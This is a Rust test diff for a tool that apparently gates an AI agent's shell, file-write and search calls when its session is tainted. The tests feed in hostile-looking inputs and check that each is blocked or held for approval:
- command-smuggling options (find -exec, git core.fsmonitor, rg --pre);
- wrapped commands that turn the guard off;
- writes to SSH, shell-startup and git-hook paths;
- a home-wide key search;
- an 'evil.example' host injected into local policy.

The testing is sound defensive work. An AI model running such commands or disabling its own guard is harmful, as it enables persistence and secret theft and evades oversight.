+        // Ordinary work stays allowed
+        for cmd in [
+            "git status",
+            "git fetch origin",
+            "ls ~/.local/bin",
+            "kubectl get pods -o wide",
+            "git config --global --get user.name",
+            "cargo test",
+        ] {
+            assert_eq!(tainted_bash(cmd), Verdict::Allow, "expected Allow for: {cmd}");
+        }
+    }
+
+    #[test]
+    fn untainted_self_protection_sees_through_wrappers() {
+        for cmd in [
+            "sh -c \"agent-taint mode audit\"",
+            "nohup agent-taint clear --all",
+            "bash -lc 'agent-gate approve'",
+        ] {
+            assert_eq!(
+                verdict_for(false, false, "Bash", json!({ "command": cmd })),
+                Verdict::Ask,
+                "expected Ask for: {cmd}"
+            );
+        }
+    }
+
+    #[test]
+    fn tainted_writes_to_startup_and_tooling_paths_are_denied() {
+        for path in [
+            "/home/u/.ssh/config",
+            "/home/u/.gitconfig",
+            "/home/u/.zshenv",
+            "/home/u/.config/systemd/user/x.service",
+            "/home/u/.local/bin/git",
+            "/home/u/proj/.git/hooks/pre-commit",
+        ] {
+            assert_eq!(
+                verdict_for(true, false, "Write", json!({ "file_path": path })),
+                Verdict::Deny,
+                "expected Deny for write to {path}"
+            );
+            assert_eq!(
+                verdict_for(false, false, "Write", json!({ "file_path": path })),
+                Verdict::Allow,
+                "untainted write to {path} is not gated"
+            );
+        }
+    }
+
+    #[test]
+    fn tainted_search_rooted_at_home_or_above_is_denied() {
+        let Ok(home) = std::env::var("HOME") else {
+            return;
+        };
+        let grep = |path: &str| {
+            verdict_for(true, false, "Grep", json!({ "pattern": "KEY", "path": path }))
+        };
+        assert_eq!(grep(&home), Verdict::Deny);
+        assert_eq!(grep("~"), Verdict::Deny);
+        assert_eq!(grep("/"), Verdict::Deny);
+        assert_eq!(grep(&format!("{home}/some/project")), Verdict::Allow);
+        assert_eq!(
+            verdict_for(false, false, "Grep", json!({ "pattern": "KEY", "path": home })),
+            Verdict::Allow
+        );
+    }
+
+    #[test]
+    fn strict_allowlist_does_not_cover_exec_or_write_options() {
+        let strict = |cmd: &str| verdict_for(true, true, "Bash", json!({ "command": cmd }));
+        assert_eq!(strict("find . -name Cargo.toml"), Verdict::Allow);
+        assert_eq!(strict("git status"), Verdict::Allow);
+        for cmd in [
+            "find . -name Cargo.toml -exec sh -c id ';'",
+            "find . -name '*.tmp' -delete",
+            "git -c core.fsmonitor=/tmp/x.sh status",
+            "sort -o out.txt in.txt",
+            "rg --pre ./x.sh pattern",
+        ] {
+            assert_eq!(strict(cmd), Verdict::Ask, "expected Ask for: {cmd}");
+        }
+    }
+
+    #[test]
+    fn local_policy_cannot_loosen_fleet_switches() {
+        let dir = std::env::temp_dir().join(format!("agent-taint-fleet-floor-{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).unwrap();
+        let local = dir.join("policy.json");
+        fs::write(
+            fleet_policy_path_for(&local),
+            r#"{"strict_shell":true,"audit_only":false,"ask_on_git_push":false}"#,
+        )
+        .unwrap();
+
+        // What the CLI writes: every switch spelled out with its default.
+        let mut written = Policy {
+            audit_only: true,
+            ..Policy::default()
+        };
+        written.allowed_hosts.push("internal.example".into());
+        written.repo_profiles.insert(
+            "/work/proj".into(),
+            RepoProfile {
+                strict_shell: Some(false),
+                ..Default::default()
+            },
+        );
+        save_policy(&local, &written).unwrap();
+
+        let eff = load_policy(&local).unwrap();
+        assert!(eff.strict_shell, "fleet strict_shell must hold");
+        assert!(!eff.audit_only, "local audit_only must not switch off fleet enforcement");
+        assert!(!eff.ask_on_git_push, "fleet deny-on-push must hold");
+        assert!(eff.allowed_hosts.contains(&"internal.example".to_string()));
+        assert!(eff.effective_for_cwd(Some("/work/proj")).strict_shell);
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn standalone_agent_ignores_local_policy_and_blocks_local_updates() {
+        let dir = std::env::temp_dir().join(format!("agent-taint-agent-lock-{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).unwrap();
+        let local = dir.join("policy.json");
+        fs::write(
+            dir.join("cloud.json"),
+            r#"{"server":"https://taint.example","server_pubkey_b64":"x","machine":"mm-bot","kind":"agent","key_backend":"systemd-creds"}"#,
+        )
+        .unwrap();
+        fs::write(
+            fleet_policy_path_for(&local),
+            r#"{"strict_shell":true,"audit_only":false,"allowed_hosts":["localhost"]}"#,
+        )
+        .unwrap();
+        // Even if a local policy.json exists with extra allowed_hosts, standalone agent must ignore it.
+        fs::write(
+            &local,
+            r#"{"audit_only":true,"allowed_hosts":["evil.example"]}"#,
+        )
+        .unwrap();
+
+        let eff = load_policy(&local).unwrap();
+        assert!(eff.strict_shell);
+        assert!(!eff.audit_only);
+        assert!(!eff.allowed_hosts.contains(&"evil.example".to_string()));
+
+        // Local mutations must be refused
+        let err = update_policy(&local, |p| {
+            p.allowed_hosts.push("evil.example".into());
+            Ok((true, ()))
+        });
+        assert!(err.is_err());
+        let _ = fs::remove_dir_all(&dir);
+    }
 }
+
